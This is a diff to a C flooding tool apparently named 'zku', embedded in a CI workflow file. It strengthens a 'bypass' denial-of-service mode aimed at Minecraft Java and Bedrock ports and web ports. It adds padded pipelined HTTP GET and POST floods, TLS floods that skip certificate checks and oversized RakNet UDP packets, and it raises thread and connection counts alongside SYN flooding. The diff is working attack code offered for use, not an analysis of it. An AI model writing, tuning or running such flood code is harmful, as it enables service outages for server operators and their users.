@@ -66,10 +66,17 @@ jobs:
           #define REQ_MAX   16384
           #define PAY_MAX   1442
           #define SYN_OPTLEN 20
-          #define BSLOT     96
+          #define BSLOT     160
+          #define PAD_LEN   640
+          #define PIPE_GET  8
+          #define PIPE_POST 2
+          #define POST_BODY 8192
+          #define FLOW_BUDGET 262144
+          #define FLOW_LIFE 8000
           enum { ST_CONN = 0, ST_TLS = 1, ST_WR = 2, ST_RD = 3 };
           enum { PL_RAW = 0, PL_RAKNET = 1 };
-          enum { BP_STATUS = 1, BP_LOGIN = 2, BP_LEGACY = 3, BP_RAKNET = 4, BP_HTTP = 5, BP_QUERY = 6 };
+          enum { BP_STATUS = 1, BP_LOGIN = 2, BP_LEGACY = 3, BP_RAKNET = 4, BP_HTTP = 5,
+                 BP_QUERY = 6, BP_POST = 7, BP_TLS = 8 };
 
           typedef unsigned long long ull;
           static volatile sig_atomic_t g_run = 1;
@@ -382,29 +389,38 @@ jobs:
               return NULL;
           }
 
-          /* ── bypass engine: real handshakes, app-layer payloads, per-port shapes ── */
+          /* ── bypass engine ── */
 
           typedef struct { struct sockaddr_in dst; const char *host; int port; int strat; } barg_t;
+
+          typedef struct {
+              int fd, state, off, sent;
+              long long born, deadline;
+          #ifndef NO_TLS
+              SSL *ssl;
+          #endif
+          } bslot_t;
 
           static int pick_strat(int i, int port)
           {
               static const int be[]  = {4,4,4,4,4,4};
-              static const int mc[]  = {1,2,1,2,3,6};
-              static const int web[] = {5,5,1,2,5};
-              static const int any[] = {1,2,4,3,5,2};
+              static const int mc[]  = {1,2,1,3,6,2};
+              static const int web[] = {8,5,8,7,8,5};
+              static const int any[] = {5,8,4,1,2,3};
               if (port == 19132 || port == 19133) return be[i % 6];
               if (port == 25565) return mc[i % 6];
-              if (port == 80 || port == 443 || port == 8080 || port == 8443) return web[i % 5];
+              if (port == 80 || port == 443 || port == 8080 || port == 8443) return web[i % 6];
               return any[i % 6];
           }
 
-          static int flow_open(struct sockaddr_in *dst)
+          static int flow_open(struct sockaddr_in *dst, int big)
           {
               int fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK, 0);
               if (fd < 0) return -1;
-              int one = 1, rb = 4096;
+              int one = 1, rb = 65536, sb = big ? (4 << 20) : (256 << 10);
               setsockopt(fd, IPPROTO_TCP, TCP_NODELAY, &one, sizeof one);
               setsockopt(fd, SOL_SOCKET, SO_RCVBUF, &rb, sizeof rb);
+              setsockopt(fd, SOL_SOCKET, SO_SNDBUF, &sb, sizeof sb);
           #ifdef TCP_FASTOPEN_CONNECT
               setsockopt(fd, IPPROTO_TCP, TCP_FASTOPEN_CONNECT, &one, sizeof one);
           #endif
@@ -412,76 +428,216 @@ jobs:
               return fd;
           }
 
-          typedef struct { int fd, state, blen; long long deadline; unsigned char buf[700]; } bslot_t;
-
-          static void bslot_open(bslot_t *s, barg_t *a, int ep, unsigned *st)
+          static int build_batch(unsigned char *out, size_t cap, const char *host, int port, int strat, unsigned *st)
           {
-              s->fd = flow_open(&a->dst);
+              if (strat == BP_STATUS) return mc_payload(out, host, port, 1, st);
+              if (strat == BP_LOGIN)  return mc_payload(out, host, port, 2, st);
+              if (strat == BP_LEGACY) { out[0] = 0xfe; out[1] = 0x01; return 2; }
+
+              char pad[PAD_LEN];
+              for (int i = 0; i < PAD_LEN - 1; i++) pad[i] = (char)('a' + (rnd32(st) % 26));
+              pad[PAD_LEN - 1] = 0;
+
+              int n = 0;
+              int reps = (strat == BP_POST) ? PIPE_POST : PIPE_GET;
+              for (int r = 0; r < reps; r++) {
+                  int w;
+                  if (strat == BP_POST) {
+                      w = snprintf((char*)out + n, cap - (size_t)n,
+                          "POST /?%08x HTTP/1.1\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\n"
+                          "Content-Type: application/octet-stream\r\nContent-Length: %d\r\n"
+                          "X-Pad: %s\r\nConnection: keep-alive\r\n\r\n",
+                          rnd32(st), host, POST_BODY, pad);
+                      if (w <= 0 || (size_t)(n + w + POST_BODY) > cap) break;
+                      n += w;
+                      memset(out + n, 'B', POST_BODY);
+                      n += POST_BODY;
+                  } else {
+                      w = snprintf((char*)out + n, cap - (size_t)n,
+                          "GET /?%08x HTTP/1.1\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\n"
+                          "Accept: */*\r\nX-Pad: %s\r\nConnection: keep-alive\r\n\r\n",
+                          rnd32(st), host, pad);
+                      if (w <= 0 || (size_t)(n + w) > cap) break;
+                      n += w;
+                  }
+              }
+              return n;
+          }
+
+          static void slot_arm(bslot_t *s, int ep)
+          {
+              struct epoll_event e;
+              memset(&e, 0, sizeof e);
+              e.events = EPOLLIN | EPOLLOUT;
+              e.data.ptr = s;
+              epoll_ctl(ep, EPOLL_CTL_MOD, s->fd, &e);
+          }
+
+          static void slot_close(bslot_t *s, int ep)
+          {
+          #ifndef NO_TLS
+              if (s->ssl) { SSL_free(s->ssl); s->ssl = NULL; }
+          #endif
+              if (s->fd >= 0) {
+                  epoll_ctl(ep, EPOLL_CTL_DEL, s->fd, NULL);
+                  close(s->fd);
+              }
+              s->fd = -1;
+              s->state = 0;
+          }
+
+          static void slot_open(bslot_t *s, barg_t *a, int ep, unsigned *st)
+          {
+              int big = (a->strat == BP_HTTP || a->strat == BP_POST || a->strat == BP_TLS);
+              s->fd = flow_open(&a->dst, big);
               if (s->fd < 0) { s->state = 0; return; }
-              s->blen = 0;
-              if (a->strat == BP_STATUS)      s->blen = mc_payload(s->buf, a->host, a->port, 1, st);
-              else if (a->strat == BP_LOGIN)  s->blen = mc_payload(s->buf, a->host, a->port, 2, st);
-              else if (a->strat == BP_LEGACY) { s->buf[0] = 0xfe; s->buf[1] = 0x01; s->blen = 2; }
-              else s->blen = snprintf((char*)s->buf, sizeof s->buf,
-                  "GET /?%08x HTTP/1.1\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\n"
-                  "Accept: */*\r\nConnection: close\r\n\r\n", rnd32(st), a->host);
-              s->state = 1;
+              s->off = 0;
+              s->sent = 0;
+              s->born = ms_now();
+              s->deadline = s->born + FLOW_LIFE;
+          #ifndef NO_TLS
+              s->ssl = NULL;
+              if (a->strat == BP_TLS && g_ctx) {
+                  s->ssl = SSL_new(g_ctx);
+                  if (!s->ssl) { close(s->fd); s->fd = -1; s->state = 0; return; }
+                  SSL_set_fd(s->ssl, s->fd);
+                  SSL_set_tlsext_host_name(s->ssl, a->host);
+              }
+          #endif
+              s->state = (a->strat == BP_TLS && g_ctx) ? 2 : 1;
               struct epoll_event e = { .events = EPOLLOUT, .data.ptr = s };
-              if (epoll_ctl(ep, EPOLL_CTL_ADD, s->fd, &e) != 0) { close(s->fd); s->fd = -1; s->state = 0; }
+              if (epoll_ctl(ep, EPOLL_CTL_ADD, s->fd, &e) != 0) slot_close(s, ep);
           }
 
           static void *bypass_loop(void *p)
           {
               barg_t *a = (barg_t*)p;
+              int one_shot = (a->strat == BP_STATUS || a->strat == BP_LOGIN || a->strat == BP_LEGACY);
+              size_t pcap = 32768;
+
+              unsigned char *pbuf = (unsigned char*)malloc(pcap);
               bslot_t *sl = (bslot_t*)calloc(BSLOT, sizeof(bslot_t));
-              if (!sl) return NULL;
+              if (!pbuf || !sl) { free(pbuf); free(sl); return NULL; }
               int ep = epoll_create1(0);
-              if (ep < 0) { free(sl); return NULL; }
+              if (ep < 0) { free(pbuf); free(sl); return NULL; }
 
               unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
-              for (int i = 0; i < BSLOT; i++) { sl[i].fd = -1; bslot_open(&sl[i], a, ep, &st); }
+              int plen = build_batch(pbuf, pcap, a->host, a->port, a->strat, &st);
+              long long rebuilt = ms_now();
+
+              for (int i = 0; i < BSLOT; i++) { sl[i].fd = -1; slot_open(&sl[i], a, ep, &st); }
 
               struct epoll_event evs[128];
+              unsigned char junk[8192];
+
               while (g_run) {
-                  int n = epoll_wait(ep, evs, 128, 40);
+                  int n = epoll_wait(ep, evs, 128, 30);
                   long long now = ms_now();
+
+                  if (!one_shot && now - rebuilt > 20000) {
+                      plen = build_batch(pbuf, pcap, a->host, a->port, a->strat, &st);
+                      rebuilt = now;
+                  }
+
                   for (int i = 0; i < n; i++) {
                       bslot_t *s = (bslot_t*)evs[i].data.ptr;
                       uint32_t e = evs[i].events;
                       if (s->fd < 0) { s->state = 0; continue; }
-                      if (s->state == 1 && (e & (EPOLLOUT | EPOLLERR | EPOLLHUP))) {
+
+                      int ready = 0;
+                      if (s->state == 1) {
                           int err = 0; socklen_t el = sizeof err;
+                          if (e & (EPOLLERR | EPOLLHUP)) { slot_close(s, ep); continue; }
+                          if (!(e & EPOLLOUT)) continue;
                           if (getsockopt(s->fd, SOL_SOCKET, SO_ERROR, &err, &el) != 0 || err) {
-                              close(s->fd); s->fd = -1; s->state = 0; continue;
+                              slot_close(s, ep); continue;
                           }
-                          ssize_t w = write(s->fd, s->buf, (size_t)s->blen);
-                          if (w > 0) {
-                              atomic_fetch_add_explicit(&g_bytes, (ull)w, memory_order_relaxed);
-                              atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
-                          }
-                          s->state = 2;
-                          s->deadline = now + (a->strat == BP_LOGIN ? 1500 : 300);
-                          struct epoll_event m = { .events = EPOLLIN, .data.ptr = s };
-                          epoll_ctl(ep, EPOLL_CTL_MOD, s->fd, &m);
-                      } else if (s->state == 2) {
-                          unsigned char rb[2048];
-                          ssize_t r;
-                          while ((r = read(s->fd, rb, sizeof rb)) > 0) { }
-                          if (r == 0 || (e & (EPOLLERR | EPOLLHUP))) {
-                              close(s->fd); s->fd = -1; s->state = 0;
+                          s->state = 3;
+                          ready = 1;
+                      }
+          #ifndef NO_TLS
+                      else if (s->state == 2) {
+                          if (!s->ssl) { slot_close(s, ep); continue; }
+                          int r = SSL_connect(s->ssl);
+                          if (r == 1) { s->state = 3; ready = 1; }
+                          else {
+                              int se = SSL_get_error(s->ssl, r);
+                              if (se == SSL_ERROR_WANT_READ) {
+                                  struct epoll_event m = { .events = EPOLLIN, .data.ptr = s };
+                                  epoll_ctl(ep, EPOLL_CTL_MOD, s->fd, &m);
+                              } else if (se == SSL_ERROR_WANT_WRITE) slot_arm(s, ep);
+                              else slot_close(s, ep);
+                              continue;
                           }
                       }
+          #endif
+                      else if (s->state == 3) ready = 1;
+                      if (!ready) continue;
+
+                      if (e & (EPOLLERR | EPOLLHUP)) { slot_close(s, ep); continue; }
+
+                      if (e & EPOLLIN) {
+                          ssize_t r;
+          #ifndef NO_TLS
+                          if (s->ssl) r = SSL_read(s->ssl, junk, sizeof junk);
+                          else
+          #endif
+                          r = read(s->fd, junk, sizeof junk);
+                          if (r == 0) { slot_close(s, ep); continue; }
+                      }
+
+                      int dead = 0;
+                      while (s->off < plen) {
+                          ssize_t w;
+          #ifndef NO_TLS
+                          if (s->ssl) {
+                              w = SSL_write(s->ssl, pbuf + s->off, plen - s->off);
+                              if (w <= 0) {
+                                  int se = SSL_get_error(s->ssl, (int)w);
+                                  if (se == SSL_ERROR_WANT_WRITE || se == SSL_ERROR_WANT_READ) break;
+                                  dead = 1;
+                                  break;
+                              }
+                          } else
+          #endif
+                          {
+                              w = write(s->fd, pbuf + s->off, (size_t)(plen - s->off));
+                              if (w < 0) {
+                                  if (errno == EAGAIN || errno == EWOULDBLOCK) break;
+                                  if (errno == EINTR) continue;
+                                  dead = 1;
+                                  break;
+                              }
+                          }
+                          s->off += (int)w;
+                          s->sent += (int)w;
+                          atomic_fetch_add_explicit(&g_bytes, (ull)w, memory_order_relaxed);
+                          atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+                          if (one_shot) break;
+                          if (s->sent >= FLOW_BUDGET) { dead = 1; break; }
+                      }
+                      if (dead) { slot_close(s, ep); continue; }
+
+                      if (s->off >= plen) {
+                          if (one_shot) {
+                              if (s->deadline > s->born + 500) s->deadline = s->born + 500;
+                          } else {
+                              s->off = 0;
+                          }
+                      }
+                      slot_arm(s, ep);
                   }
+
                   int opened = 0;
-                  for (int i = 0; i < BSLOT && opened < 48; i++) {
+                  for (int i = 0; i < BSLOT && opened < 32; i++) {
                       bslot_t *s = &sl[i];
-                      if (s->state == 2 && now >= s->deadline) { close(s->fd); s->fd = -1; s->state = 0; }
-                      if (s->state == 0) { bslot_open(s, a, ep, &st); opened++; }
+                      if (s->fd >= 0 && now >= s->deadline) slot_close(s, ep);
+                      if (s->state == 0) { slot_open(s, a, ep, &st); opened++; }
                   }
                   if (!n && !opened) usleep(2000);
               }
-              for (int i = 0; i < BSLOT; i++) if (sl[i].fd >= 0) close(sl[i].fd);
-              close(ep); free(sl);
+              for (int i = 0; i < BSLOT; i++) if (sl[i].fd >= 0) slot_close(&sl[i], ep);
+              close(ep); free(pbuf); free(sl);
               return NULL;
           }
 
@@ -494,10 +650,10 @@ jobs:
               setsockopt(fd, SOL_SOCKET, SO_SNDBUF, &sb, sizeof sb);
               unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
               unsigned char rb[512];
+              unsigned char buf[PAY_MAX];
               int flip = 0;
 
               while (g_run) {
-                  unsigned char buf[64];
                   int n = 0;
                   if (a->strat == BP_QUERY) {
                       buf[0] = 0xfe; buf[1] = 0xfd; buf[2] = 0x09;
@@ -505,7 +661,7 @@ jobs:
                       memcpy(buf + 3, &sid, 4);
                       memset(buf + 7, 0, 4);
                       n = 11;
-                  } else if ((++flip & 1) == 0) {
+                  } else if ((++flip & 3) == 0) {
                       memset(buf, 0, 33);
                       buf[0] = 0x01;
                       ull t = (ull)time(NULL) * 1000ull + (rnd32(&st) & 0x3ff);
@@ -515,10 +671,12 @@ jobs:
                       memcpy(buf + 25, &g, 8);
                       n = 33;
                   } else {
+                      memset(buf, 0, 33);
                       buf[0] = 0x05;
                       memcpy(buf + 1, RAKNET_MAGIC, 16);
                       buf[17] = 0x00;
-                      n = 18;
+                      for (int i = 18; i < 1200; i++) buf[i] = (unsigned char)(rnd32(&st) >> 24);
+                      n = 1200;
                   }
                   if (sendto(fd, buf, (size_t)n, 0, (struct sockaddr*)&a->dst, sizeof a->dst) > 0) {
                       atomic_fetch_add_explicit(&g_bytes, (ull)n, memory_order_relaxed);
@@ -542,7 +700,7 @@ jobs:
 
               while (g_run) {
                   int m = mc_payload(pkt, a->host, a->port, 1, &st);
-                  int fd = flow_open(&a->dst);
+                  int fd = flow_open(&a->dst, 0);
                   if (fd < 0) continue;
                   struct pollfd pf = { .fd = fd, .events = POLLOUT };
                   if (poll(&pf, 1, 400) > 0) {
@@ -553,7 +711,7 @@ jobs:
                               atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
                           }
                           struct pollfd rf = { .fd = fd, .events = POLLIN };
-                          unsigned char rb[1024];
+                          unsigned char rb[2048];
                           if (poll(&rf, 1, 250) > 0) read(fd, rb, sizeof rb);
                       }
                   }
@@ -805,6 +963,11 @@ jobs:
               int ncpu = (int)sysconf(_SC_NPROCESSORS_ONLN);
               if (ncpu < 1) ncpu = 1;
 
+          #ifndef NO_TLS
+              g_ctx = SSL_CTX_new(TLS_client_method());
+              if (g_ctx) SSL_CTX_set_verify(g_ctx, SSL_VERIFY_NONE, NULL);
+          #endif
+
               pthread_t stid;
               pthread_create(&stid, NULL, stats_thread, NULL);
 
@@ -821,7 +984,7 @@ jobs:
                   for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
               }
               else if (!strcmp(mode, "bypass")) {
-                  int nt = ncpu * 2; if (nt < 8) nt = 8; if (nt > 64) nt = 64;
+                  int nt = ncpu * 6; if (nt < 24) nt = 24; if (nt > 96) nt = 96;
                   int udponly = (port == 19132 || port == 19133);
                   barg_t *args = (barg_t*)calloc((size_t)nt, sizeof(barg_t));
                   targ_t ta = { .dst = dst };
@@ -837,10 +1000,10 @@ jobs:
                       else
                           pthread_create(&th[k++], NULL, bypass_loop, &args[i]);
                   }
-                  int ns = udponly ? nt / 4 : nt / 3;
+                  int ns = udponly ? nt / 4 : nt / 4;
                   if (ns < 2) ns = 2;
                   for (int i = 0; i < ns && k < 256; i++) pthread_create(&th[k++], NULL, syn_thread, &ta);
-                  printf("[zku] bypass %s:%d flows=%d thr=%d dur=%ld\n", host, port, BSLOT, k, dur);
+                  printf("[zku] bypass %s:%d flows=%d thr=%d dur=%ld\n", host, port, BSLOT * nt, k, dur);
                   for (long s = 0; s < dur && g_run; s++) sleep(1);
                   g_run = 0;
                   for (int i = 0; i < k; i++) pthread_join(th[i], NULL);
@@ -898,9 +1061,7 @@ jobs:
                   if (pipe > 64) pipe = 64;
           #ifndef NO_TLS
                   if (g_tls) {
-                      g_ctx = SSL_CTX_new(TLS_client_method());
                       if (!g_ctx) { fprintf(stderr, "ssl init failed\n"); return 1; }
-                      SSL_CTX_set_verify(g_ctx, SSL_VERIFY_NONE, NULL);
                   }
           #else
                   g_tls = 0;
@@ -919,14 +1080,14 @@ jobs:
                   g_run = 0;
                   for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
                   free(ctxs);
-          #ifndef NO_TLS
-                  if (g_ctx) SSL_CTX_free(g_ctx);
-          #endif
               }
 
               g_run = 0;
               pthread_join(stid, NULL);
               printf("\nTOTAL: %.2f GB, %llu hits\n", atomic_load(&g_bytes) / 1e9, atomic_load(&g_events));
+          #ifndef NO_TLS
+              if (g_ctx) SSL_CTX_free(g_ctx);
+          #endif
               return 0;
           }
           zkuEOF
